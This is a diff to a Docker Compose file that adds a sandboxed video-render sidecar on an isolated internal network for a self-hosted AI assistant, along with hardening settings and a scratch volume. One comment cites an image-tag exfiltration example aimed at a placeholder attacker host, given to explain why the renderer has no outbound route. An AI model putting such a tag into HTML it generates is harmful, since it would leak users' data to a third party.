@@ -312,7 +312,9 @@ services:
     # keeps its own egress through `edge`/`internal`. `sandbox` is the same shape for
     # the pysandbox sidecar (EXACT_MATH_TOOLS_PLAN.md): the api is its only caller, and
     # keeping the membership to exactly those two is what makes the sandbox's
-    # egress-free claim true — `test_pysandbox_server.py` asserts it. `browser` is the
+    # egress-free claim true — `test_pysandbox_server.py` asserts it. `video` is the same
+    # again for videorender (HTML_VIDEO_PLAN.md), asserted by `test_videorender_server.py`.
+    # `browser` is the
     # fenced network the headless browser sits on (BROWSER_AGENT_PLAN.md §2): the api drives
     # it over MCP, and `test_browser_compose.py` asserts nothing else but the egress proxy
     # joins it. `coder_core` (CODER_SESSIONS_PLAN.md §3) is deliberately NOT listed: the api
@@ -329,6 +331,7 @@ services:
       render:
       radio:
       sandbox:
+      video:
       panel:
       browser:
       fetchers:
@@ -1205,8 +1208,8 @@ services:
   # On `render`, which is declared `internal: true` below: this container has NO route off
   # the box. That is the outer of two locks (server.py aborts every non-data request too),
   # because the HTML it renders is model-authored and `<img src="http://attacker/?d=...">`
-  # is the obvious exfiltration primitive. It also never receives owner images — callers
-  # render a TRANSPARENT overlay and composite it over the photo inside the firewall.
+  # is the obvious exfiltration primitive. Owner images it is given (the `render_html` tool
+  # inlines them as data: URIs) cannot leave either, for the same two reasons.
   #
   # Chromium is heavy but idle-unloads after HTMLRENDER_IDLE_TTL_SECONDS, so an idle box
   # pays only the uvicorn baseline; mem_limit caps a burst. Stock stack (no profile) like
@@ -1224,6 +1227,42 @@ services:
     environment:
       HTMLRENDER_IDLE_TTL_SECONDS: ${HTMLRENDER_IDLE_TTL_SECONDS:-300}
     networks: [render]
+
+  # Model-authored HTML/SVG/GSAP pages in, MP4 out (docs/plans/HTML_VIDEO_PLAN.md, V0).
+  # HyperFrames seeks a virtual clock per frame and captures each one through Chrome's
+  # BeginFrame, then FFmpeg encodes. The page is untrusted (Jerv wrote it) and the project
+  # carries owner images and audio, so it sits behind the same fence as `pysandbox`:
+  # - `video` is declared `internal: true` and only `videorender` + `api` join it, so a
+  #   page has no route off the box and nothing else on the network to reach. Inside, the
+  #   producer's PRODUCER_RESTRICT_PAGE_NETWORK refuses loopback and link-local too, which
+  #   is why the sidecar's own HTTP port needs no token.
+  # - `read_only` root + a scratch volume (a render's frames do not fit in RAM) + a tmpfs
+  #   `/tmp`; server.py wipes scratch at startup and after every job.
+  # - `cap_drop: ALL` + `no-new-privileges` + a non-root user + `pids_limit`.
+  # It holds no database URL, no blob volume, no secrets. mem_limit/cpus are overridable
+  # because a 1080p render is the heaviest thing on the box after the models.
+  # Stock stack (no profile): a plain `up -d` — what a PWA update runs — brings it up.
+  videorender:
+    logging: *logbound
+    image: jbrain2-videorender:local
+    build:
+      context: ./src
+      dockerfile: deploy/Dockerfile.videorender
+    restart: unless-stopped
+    read_only: true
+    tmpfs:
+      - /tmp:size=512m,mode=1777
+    volumes:
+      - videorender_scratch:/scratch
+    shm_size: 2gb  # headless Chromium crashes on the default 64m /dev/shm
+    mem_limit: ${VIDEORENDER_MEM_LIMIT:-10g}
+    cpus: ${VIDEORENDER_CPUS:-8}
+    pids_limit: 1024
+    cap_drop: [ALL]
+    security_opt: [no-new-privileges:true]
+    environment:
+      VIDEORENDER_WORKERS: ${VIDEORENDER_WORKERS:-4}
+    networks: [video]
 
   # Python code in, stdout + final value + error out (docs/archive/EXACT_MATH_TOOLS_PLAN.md).
   # The `run_python` tool's executor, and the reason ASSISTANT.md's "no code execution in the
@@ -1541,6 +1580,11 @@ networks:
   # service above, and the one the others are allowed to assume.
   sandbox:
     internal: true
+  # EGRESS-FREE by declaration, same as `sandbox`: only `videorender` + `api` join it. The
+  # renderer executes model-authored pages over owner images and audio; with no gateway and
+  # no other member, a page has nowhere to send them.
+  video:
+    internal: true
   # EGRESS-FREE by declaration, same as `render` and `radio`: only `endpoint` + `api`
   # join it. The panel flasher writes a bootloader to a device the owner cannot recover
   # without a cable, and it has no business reaching the internet to do it.
@@ -1581,6 +1625,9 @@ networks:
 
 volumes:
   blobs:
+  # videorender's frame and project scratch. Holds nothing between jobs (server.py wipes it
+  # at boot and after every job), so it is not backed up.
+  videorender_scratch:
   # The /internal callers' tokens (see the api service). Not backed up: the api mints
   # fresh ones into an empty volume on its next start.
   internal_secrets:
